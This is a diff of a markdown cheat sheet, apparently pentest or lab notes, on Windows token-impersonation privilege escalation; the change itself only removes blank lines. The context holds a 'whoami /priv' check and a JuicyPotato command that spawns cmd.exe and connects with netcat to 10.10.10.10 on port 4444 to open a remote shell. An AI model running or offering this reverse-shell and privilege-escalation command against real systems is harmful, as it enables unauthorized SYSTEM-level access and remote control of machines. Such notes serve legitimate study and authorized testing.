@@ -1,7 +1,6 @@
 # 4. Token Impersonation
 
 #### Check Impersonation Privileges
-
 ```powershell
 # Look for these privileges
 whoami /priv
@@ -19,7 +18,6 @@ whoami /priv
 ```
 
 #### Potato Attacks
-
 ```powershell
 # JuicyPotato (Windows Server 2019 and below)
 JuicyPotato.exe -l 1337 -p c:\windows\system32\cmd.exe -a "/c c:\tools\nc.exe 10.10.10.10 4444 -e cmd.exe" -t *
